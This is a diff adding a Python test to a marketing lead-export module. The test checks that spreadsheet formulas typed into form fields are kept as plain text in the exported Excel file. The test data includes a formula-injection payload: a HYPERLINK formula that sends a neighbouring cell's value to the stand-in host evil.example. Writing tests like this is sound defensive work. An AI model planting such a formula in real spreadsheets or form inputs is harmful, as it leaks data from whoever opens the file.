@@ -613,3 +613,16 @@ def test_export_filter_already_exported_or_not():
     assert ids(lead_excel.filtered(exported=["yes"])) == ["meta:90081"]
     assert ids(lead_excel.filtered(exported=["no"])) == ["meta:90082"]
     assert len(lead_excel.filtered(exported=["yes", "no"])) == 2
+
+
+def test_excel_never_turns_form_text_into_formulas():
+    from openpyxl import load_workbook
+
+    from apps.marketing import lead_excel
+
+    services.import_lead(lead_data(91, field_data=[
+        {"name": "full_name", "values": ['=HYPERLINK("https://evil.example/?"&E3,"click")']},
+        {"name": "phone_number", "values": ["+393451239191"]}, {"name": "quale_trattamento", "values": ["=1+1"]}]))
+    sheet = load_workbook(lead_excel.workbook()[0]).active
+    cells = [c for row in sheet.iter_rows() for c in row if isinstance(c.value, str) and c.value.startswith("=")]
+    assert cells and all(c.data_type == "s" for c in cells)  # kept as text
